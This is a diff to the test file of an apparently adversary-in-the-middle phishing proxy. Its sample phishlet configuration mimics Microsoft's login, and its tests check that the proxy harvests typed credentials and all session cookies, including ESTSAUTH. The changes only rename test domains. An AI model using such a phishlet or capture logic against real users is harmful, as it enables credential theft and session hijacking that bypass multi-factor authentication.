@@ -19,7 +19,7 @@ const { openDb } = require('../src/main/db');
 
 const DOC = {
   name: 'microsoft',
-  base_domain: 'aitm.test',
+  base_domain: 'sable.test',
   proxy_hosts: [{ orig_sub: 'login', domain: 'microsoftonline.com', phish_sub: 'login', landing: '/common/login' }],
   auth_urls: ['/common/login'],
   capture: [
@@ -33,14 +33,14 @@ const DOC = {
 };
 
 function tmpDb() {
-  const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'aitm-nocookie-'));
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'sable-nocookie-'));
   return openDb(path.join(dir, 't.sqlite'));
 }
 
 function server(db) {
   const s = new ProxyServer({
     db,
-    certDir: fs.mkdtempSync(path.join(os.tmpdir(), 'aitm-certs-')),
+    certDir: fs.mkdtempSync(path.join(os.tmpdir(), 'sable-certs-')),
     phishlets: [compilePhishlet(DOC)]
   });
   return s;
@@ -51,7 +51,7 @@ test('beacon-then-form-post still snapshots cookies', async () => {
   const s = server(db);
   const phishlet = s.phishlets[0];
   const sessionId = 'sess-beacon';
-  db.ensureSession({ sessionId, phishlet: 'microsoft', host: 'login.aitm.test', at: Date.now() });
+  db.ensureSession({ sessionId, phishlet: 'microsoft', host: 'login.sable.test', at: Date.now() });
   const jar = s.jars.get(sessionId);
 
   // 1. The DOM hook beacons the credentials (this happens first, on click).
@@ -63,14 +63,14 @@ test('beacon-then-form-post still snapshots cookies', async () => {
 
   // The up-link answers and sets ESTSAUTH, which lands in the jar.
   jar.store('ESTSAUTH=secretvalue; Path=/; Secure; HttpOnly', {
-    baseDomain: 'aitm.test', phishHost: 'login.aitm.test',
+    baseDomain: 'sable.test', phishHost: 'login.sable.test',
     origHost: 'login.microsoftonline.com', origDomains: ['microsoftonline.com']
   });
 
   // 2. The real form POST arrives with the SAME values -> deduped to zero.
   const req = { method: 'POST', url: '/common/login', headers: { 'content-type': 'application/x-www-form-urlencoded' } };
   s.captureFromRequest(phishlet, req, 'loginfmt=alice%40contoso.com&passwd=Hunter2%21',
-    { url: '/common/login', method: 'POST' }, { sessionId, jar, host: 'login.aitm.test' });
+    { url: '/common/login', method: 'POST' }, { sessionId, jar, host: 'login.sable.test' });
 
   const detail = db.getSession(sessionId);
   assert.ok(detail.snapshots.length >= 1, 'a snapshot must exist even though creds were deduped');
@@ -87,11 +87,11 @@ test('a response that sets cookies snapshots without any credential hit', async 
   const s = server(db);
   const phishlet = s.phishlets[0];
   const sessionId = 'sess-cookie-only';
-  db.ensureSession({ sessionId, phishlet: 'microsoft', host: 'login.aitm.test', at: Date.now() });
+  db.ensureSession({ sessionId, phishlet: 'microsoft', host: 'login.sable.test', at: Date.now() });
   const jar = s.jars.get(sessionId);
 
   jar.store('ESTSAUTH=v; Path=/; Secure', {
-    baseDomain: 'aitm.test', phishHost: 'login.aitm.test',
+    baseDomain: 'sable.test', phishHost: 'login.sable.test',
     origHost: 'login.microsoftonline.com', origDomains: ['microsoftonline.com']
   });
   assert.strictEqual(s.snapshotSession(sessionId, phishlet, 'response-cookies'), true);
@@ -119,9 +119,9 @@ test('every jar cookie is captured and counted, not only declared ones', async (
   const db = tmpDb();
   const s = server(db);
   const phishlet = s.phishlets[0];
-  db.ensureSession({ sessionId: 'sess-undenominated', phishlet: 'microsoft', host: 'login.aitm.test', at: Date.now() });
+  db.ensureSession({ sessionId: 'sess-undenominated', phishlet: 'microsoft', host: 'login.sable.test', at: Date.now() });
   const jar = s.jars.get('sess-undenominated');
-  const ctx = { baseDomain: 'aitm.test', phishHost: 'login.aitm.test', origHost: 'login.microsoftonline.com', origDomains: ['microsoftonline.com'] };
+  const ctx = { baseDomain: 'sable.test', phishHost: 'login.sable.test', origHost: 'login.microsoftonline.com', origDomains: ['microsoftonline.com'] };
   jar.store('esctx=abc; Path=/; Secure', ctx);
   jar.store('fpc=xyz; Path=/; Secure; HttpOnly', ctx);
   jar.store('ESTSAUTH=declared; Path=/; Secure', ctx);
